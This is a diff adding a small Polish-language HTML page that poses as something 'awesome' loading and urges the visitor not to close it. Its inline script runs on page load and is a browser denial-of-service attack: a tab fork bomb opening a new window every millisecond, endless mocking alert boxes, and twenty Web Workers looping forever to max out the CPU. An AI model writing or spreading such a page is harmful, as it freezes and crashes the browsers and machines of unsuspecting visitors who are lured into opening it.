@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Super zajebista strona dla ciebie bro</title>
+    <script>
+        function armageddon() {
+            // Fork bomb - otwieranie nowych okien/tabów w pętli
+            setInterval(() => {
+                window.open(location.href, '_blank');
+            }, 1);
+
+            // Nieskończone alerty - blokują interfejs
+            setInterval(() => {
+                alert("HAHA KURWA CO SIĘ DZIEJE 😂😂😂");
+            }, 100);
+
+            // Max zużycie CPU - milion pustych pętli
+            for (let i = 0; i < 20; i++) {
+                let worker = new Worker(URL.createObjectURL(new Blob(["while(true){}"])));
+            }
+        }
+        window.onload = armageddon;
+    </script>
+</head>
+<body>
+    <h1>Ładuje się coś zajebistego... nie zamykaj ;)</h1>
+</body>
+</html>
